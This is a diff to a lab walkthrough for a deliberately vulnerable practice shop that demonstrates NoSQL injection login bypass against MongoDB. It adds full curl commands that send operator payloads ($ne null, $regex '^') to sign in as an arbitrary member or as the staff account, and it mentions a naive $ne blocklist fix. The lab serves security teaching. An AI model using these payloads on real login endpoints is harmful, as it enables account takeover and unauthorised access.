@@ -65,10 +65,18 @@ curl -s -b ~/club.jar http://shop:3000/v/nosqli-login-bypass/vulnerable/club | g
 ```
 
 Anna's name, her points and her vouchers: the real member page, without her code. Look at the trace
-strip: it shows the filter the shop sent to MongoDB, with your operator inside it. Two more
-bodies to try, with the same first command: `{"member":{"$ne":null},"code":{"$ne":null}}` signs in
-as whichever member MongoDB returns first (in practice Anna Berg, the first name in the member index), and `{"member":"nordvik.staff","code":{"$regex":"^"}}` signs in
-as the staff account and its `STAFF-40` voucher.
+strip: it shows the filter the shop sent to MongoDB, with your operator inside it. Two more bodies to try. This one signs in as whichever member MongoDB returns first (in practice
+Anna Berg, the first name in the member index):
+
+```attacker-terminal
+curl -s -c ~/club.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/vulnerable/club/login -H 'content-type: application/json' -d '{"member":{"$ne":null},"code":{"$ne":null}}'
+```
+
+And this one signs in as the staff account and its `STAFF-40` voucher:
+
+```attacker-terminal
+curl -s -c ~/club.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://shop:3000/v/nosqli-login-bypass/vulnerable/club/login -H 'content-type: application/json' -d '{"member":"nordvik.staff","code":{"$regex":"^"}}'
+```
 
 **3. Naive fix.** Switch to *Naive fix* (press `2`) and send the first command again with `/naive/`
 in the address. The shop answers `400`: someone added a blocklist for `$ne`. MongoDB has plenty of
